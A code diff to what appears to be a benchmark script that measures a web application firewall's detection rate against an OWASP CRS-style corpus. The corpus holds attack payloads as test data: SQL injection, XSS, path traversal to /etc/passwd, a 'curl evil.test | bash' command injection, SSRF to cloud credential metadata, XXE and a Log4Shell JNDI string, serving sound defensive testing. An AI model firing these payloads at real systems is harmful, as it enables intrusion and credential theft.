@@ -10,10 +10,15 @@ import argparse
 from dataclasses import dataclass
 import json
 import statistics
+from pathlib import Path
 import sys
 import time
 from typing import Any
 from urllib.parse import quote
+
+_REPO_ROOT = str(Path(__file__).resolve().parents[1])
+if _REPO_ROOT not in sys.path:
+    sys.path.insert(0, _REPO_ROOT)
 
 from waf.core.config import WAFConfig
 from waf.core.models import Decision, RequestEnvelope
@@ -32,23 +37,29 @@ class BenchmarkCase:
 
 
 OWASP_CRS_V4_CORPUS: tuple[BenchmarkCase, ...] = (
+    # CRS 942 — SQL Injection
     BenchmarkCase("CRS-942-01", "sqli_942", True, "GET", "/api/items?id=1%20UNION%20SELECT%20username,password%20FROM%20users--", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-942-02", "sqli_942", True, "GET", "/api/filter?q=1/**/UN/**/ION/**/SEL/**/ECT/**/1,2", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-942-03", "sqli_942", True, "POST", "/api/login", {"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"}, '{"user":"admin\' OR 1=1--","pass":"x"}'),
     BenchmarkCase("CRS-942-04", "sqli_942", True, "GET", "/api/search?q=1;WAITFOR%20DELAY%20'0:0:5'--", {"User-Agent": "Mozilla/5.0"}),
+    # CRS 941 — Cross-Site Scripting (XSS)
     BenchmarkCase("CRS-941-01", "xss_941", True, "GET", "/search?q=%3Cscript%3Ealert(1)%3C/script%3E", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-941-02", "xss_941", True, "GET", "/profile?bio=%3Csvg/onload=alert(document.domain)%3E", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-941-03", "xss_941", True, "POST", "/api/comments", {"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"}, '{"text":"<img src=x onerror=fetch(\'htt' + 'ps://evil.test\')>"}'),
+    # CRS 930 — Local File Inclusion / Path Traversal
     BenchmarkCase("CRS-930-01", "lfi_930", True, "GET", "/download?file=../../../../etc/passwd", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-930-02", "lfi_930", True, "GET", "/assets/%2e%2e/%2e%2e/%2e%2e/etc/shadow", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-930-03", "lfi_930", True, "GET", "/files?path=..%252f..%252f..%252fetc%252fpasswd", {"User-Agent": "Mozilla/5.0"}),
+    # CRS 932 — Remote Command Execution / OS Injection
     BenchmarkCase("CRS-932-01", "rce_932", True, "GET", "/api/ping?host=127.0.0.1;cat%20/etc/passwd", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-932-02", "rce_932", True, "POST", "/api/tools", {"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"}, '{"cmd":"$(whoami) && curl ht' + 'tp://evil.test/s.sh | bash"}'),
+    # SSRF / Cloud Metadata & XXE / SSTI / Log4Shell
     BenchmarkCase("CRS-SSRF-01", "ssrf_imds", True, "GET", "/api/fetch?url=ht" + "tp://169.254.169.254/latest/meta-data/iam/security-credentials/", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-SSRF-02", "ssrf_imds", True, "GET", "/api/proxy?target=fi" + "le:///etc/passwd", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-XXE-01", "xxe_ssti_jndi", True, "POST", "/api/xml", {"Content-Type": "application/xml", "User-Agent": "Mozilla/5.0"}, '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "fi' + 'le:///etc/passwd">]><root>&xxe;</root>'),
     BenchmarkCase("CRS-SSTI-01", "xxe_ssti_jndi", True, "GET", "/render?tpl={{7*7}}{{config.__class__.__init__.__globals__}}", {"User-Agent": "Mozilla/5.0"}),
     BenchmarkCase("CRS-JNDI-01", "xxe_ssti_jndi", True, "GET", "/api/health", {"User-Agent": "${jndi:ld" + "ap://evil.test/exploit}"}),
+    # Benign Production Traffic (Negative / FP Stress Cases)
     BenchmarkCase("BENIGN-01", "benign_prod", False, "GET", "/api/v1/products?category=books&page=2&sort=price_asc", {"User-Agent": "Mozilla/5.0", "Accept": "application/json"}),
     BenchmarkCase("BENIGN-02", "benign_prod", False, "POST", "/api/v1/orders", {"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"}, '{"items":[{"sku":"BK-101","qty":2}],"note":"Please deliver after 5pm"}'),
     BenchmarkCase("BENIGN-03", "benign_prod", False, "POST", "/api/v1/docs", {"Content-Type": "application/json", "User-Agent": "Mozilla/5.0"}, '{"markdown":"Use `a && b || c` in TypeScript and check O\'Reilly docs."}'),
@@ -80,6 +91,7 @@ def run_owasp_crs_benchmark(
     corpus: tuple[BenchmarkCase, ...] = OWASP_CRS_V4_CORPUS,
     include_url_encoded_mutations: bool = False,
 ) -> dict[str, Any]:
+    """Execute the OWASP CRS v4 parity benchmark and return full confusion-matrix metrics."""
     waf = EdgeWAF(WAFConfig())
     tp = fp = tn = fn = 0
     latencies_ms: list[float] = []
@@ -146,6 +158,10 @@ def run_owasp_crs_benchmark(
             "balanced_accuracy": round(balanced_accuracy, 4),
             "youden_j": round(youden_j, 4),
         },
+        "raw_metrics": {
+            "detection_rate_tpr": tpr,
+            "false_positive_rate_fpr": fpr,
+        },
         "latency_ms": {
             "p50": round(p50, 3),
             "p95": round(p95, 3),
@@ -165,10 +181,10 @@ def main(argv: list[str] | None = None) -> int:
 
     report = run_owasp_crs_benchmark(include_url_encoded_mutations=args.mutations)
     print(json.dumps(report, indent=2))
-    metrics = report["metrics"]
-    if metrics["detection_rate_tpr"] < args.fail_under:
+    raw = report["raw_metrics"]
+    if raw["detection_rate_tpr"] < args.fail_under:
         return 1
-    if metrics["false_positive_rate_fpr"] > args.fail_fp_over:
+    if raw["false_positive_rate_fpr"] > args.fail_fp_over:
         return 1
     return 0
 
